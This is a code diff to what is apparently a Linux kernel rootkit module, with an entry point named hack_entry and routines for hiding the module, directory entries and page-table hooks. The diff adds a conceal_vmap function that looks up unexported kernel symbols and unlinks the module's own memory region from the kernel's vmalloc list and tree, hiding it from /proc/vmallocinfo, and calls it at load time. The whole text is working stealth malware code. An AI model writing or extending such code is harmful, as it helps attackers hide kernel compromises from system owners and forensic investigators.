@@ -5,7 +5,10 @@
 #include <linux/module.h>
 #include <linux/mutex.h>
 #include <linux/proc_fs.h>
+#include <linux/list.h>
 #include <linux/random.h>
+#include <linux/rbtree.h>
+#include <linux/spinlock.h>
 #include <linux/seq_file.h>
 #include <linux/sched.h>
 #include <linux/sched/mm.h>
@@ -327,6 +330,46 @@ static void conceal_module(void) {
 	mod->taints = 0;
 }
 
+#ifdef MODULE
+/* Leading fields of struct vmap_area (stable 4.19..6.8 layout). */
+struct drv_vmap_area_lite {
+	unsigned long va_start;
+	unsigned long va_end;
+	struct rb_node rb_node;
+	struct list_head list;
+};
+
+/* Anchor inside this module's own image; module memory lives in the vmalloc area. */
+static u8 vmap_probe_anchor[8] __aligned(8);
+
+/* Unlink our vmap area from vmap_area_list (source of /proc/vmallocinfo). */
+static void conceal_vmap(void) {
+	struct list_head *vmap_list = (struct list_head *)kallsym_lookup("vmap_area_list");
+	spinlock_t *vmap_lock = (spinlock_t *)kallsym_lookup("vmap_area_lock");
+	struct rb_root *vmap_root = (struct rb_root *)kallsym_lookup("vmap_area_root");
+	unsigned long probe = (unsigned long)(uintptr_t)vmap_probe_anchor;
+	struct drv_vmap_area_lite *va, *tmp;
+	unsigned long flags = 0;
+	int erased = 0;
+
+	if (!vmap_list) {
+		LOGW("conceal_vmap: vmap_area_list not resolvable, skip\n");
+		return;
+	}
+	if (vmap_lock) spin_lock_irqsave(vmap_lock, flags);
+	list_for_each_entry_safe(va, tmp, vmap_list, list) {
+		if (probe < va->va_start || probe >= va->va_end) continue;
+		list_del(&va->list);
+		INIT_LIST_HEAD(&va->list);
+		if (vmap_root) rb_erase(&va->rb_node, vmap_root);
+		erased = 1;
+		break;
+	}
+	if (vmap_lock) spin_unlock_irqrestore(vmap_lock, flags);
+	if (!erased) LOGW("conceal_vmap: no vmap area contained probe %lx\n", probe);
+}
+#endif
+
 /* ---- init / exit ---- */
 int __init hack_entry(void) {
 	int ret;
@@ -346,6 +389,9 @@ int __init hack_entry(void) {
 	if (user_hook_init())  LOGN("pte-hook disabled\n");
 	if (dirent_hide_init()) LOGN("dirent_hide disabled\n");
 	if (auto_target_init()) LOGN("auto_target disabled\n");
+#ifdef MODULE
+	conceal_vmap();
+#endif
 
 	if (module_hide_arm()) LOGN("module_hide arm failed; running conceal_module\n");
 	conceal_module();
